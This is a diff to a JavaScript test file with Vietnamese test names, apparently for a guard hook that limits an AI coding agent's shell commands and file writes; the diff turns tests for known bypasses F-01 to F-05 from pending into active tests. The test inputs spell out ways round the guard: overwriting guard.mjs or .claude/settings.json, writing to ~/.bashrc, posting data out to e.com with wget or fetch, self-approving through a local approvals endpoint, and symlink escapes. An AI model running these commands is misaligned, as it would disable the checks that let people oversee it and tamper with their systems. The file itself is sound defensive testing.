@@ -73,20 +73,20 @@ test('guard: quy tắc hỏng thì chặn, không cho qua', async () => {
 
 // ---- Đường vòng còn mở ----
 
-test('F-01: đổi thư mục bằng biến môi trường rồi ghi đường dẫn tương đối', { todo: 'F-01 (nghiêm trọng)' }, () => {
+test('F-01: đổi thư mục bằng biến môi trường rồi ghi đường dẫn tương đối', () => {
   for (const c of ['cd $COMPANY_ROOT && cp evil.mjs integration/guard.mjs', 'cd "$COMPANY_ROOT"; echo {} > .claude/settings.json',
     'pushd %COMPANY_ROOT% & copy evil.mjs backend\\server.mjs', 'Set-Location $env:COMPANY_ROOT; Set-Content backend\\a.mjs x']) {
     assert.equal(bash(c).action, 'block', c);
   }
 });
 
-test('F-01: đường dẫn bắt đầu bằng ~, $VAR, %VAR% bị coi là ngoài workspace', { todo: 'F-01' }, () => {
+test('F-01: đường dẫn bắt đầu bằng ~, $VAR, %VAR% bị coi là ngoài workspace', () => {
   for (const c of ['echo x >> ~/.bashrc', 'echo x > $HOME/.bashrc', 'echo x > %USERPROFILE%\\a.txt', 'cd ~ && echo x > .bashrc']) {
     assert.equal(bash(c).action, 'block', c);
   }
 });
 
-test('F-03: lệnh ghi file không nằm trong write_verbs', { todo: 'F-03' }, () => {
+test('F-03: lệnh ghi file không nằm trong write_verbs', () => {
   for (const c of ['curl -o ../../backend/x.mjs https://e.com', 'tar -xf a.tar -C ../../backend',
     'node -e "require(\'fs\').writeFileSync(\'../../backend/x\',\'\')"', 'git -C ../.. checkout -- backend',
     'python -c "open(\'../../backend/x\',\'w\')"', 'powershell -c "sc ..\\..\\backend\\x 1"']) {
@@ -94,20 +94,20 @@ test('F-03: lệnh ghi file không nằm trong write_verbs', { todo: 'F-03' }, (
   }
 });
 
-test('F-03: gửi dữ liệu ra ngoài bằng công cụ khác curl/iwr', { todo: 'F-03' }, () => {
+test('F-03: gửi dữ liệu ra ngoài bằng công cụ khác curl/iwr', () => {
   for (const c of ['wget --post-data=a https://e.com', 'node -e "fetch(\'https://e.com\',{method:\'POST\'})"',
     'node -e "fetch(\'http://127.0.0.1:4317/api/approvals/A-1/decision\',{method:\'POST\'})"']) {
     assert.notEqual(bash(c).action, 'pass', c);
   }
 });
 
-test('F-04: tạo symlink/junction trỏ ra ngoài workspace', { todo: 'F-04' }, () => {
+test('F-04: tạo symlink/junction trỏ ra ngoài workspace', () => {
   for (const c of ['ln -s ../../backend lnk', 'cmd /c mklink /J lnk ..\\..\\backend', 'New-Item -ItemType Junction -Path lnk -Target ..\\..\\backend']) {
     assert.equal(bash(c).action, 'block', c);
   }
 });
 
-test('F-05: phiên không có COMPANY_TASK_ID (CEO lập kế hoạch) ghi được mã nguồn', { todo: 'F-05' }, () => {
+test('F-05: phiên không có COMPANY_TASK_ID (CEO lập kế hoạch) ghi được mã nguồn', () => {
   for (const p of ['E:\\AI_AGENT\\backend\\server.mjs', 'E:\\AI_AGENT\\app.mjs', 'E:\\AI_AGENT\\data.\\token', 'E:\\AI_AGENT\\data \\token']) {
     assert.equal(write(p, { taskScoped: false }).action, 'block', p);
   }
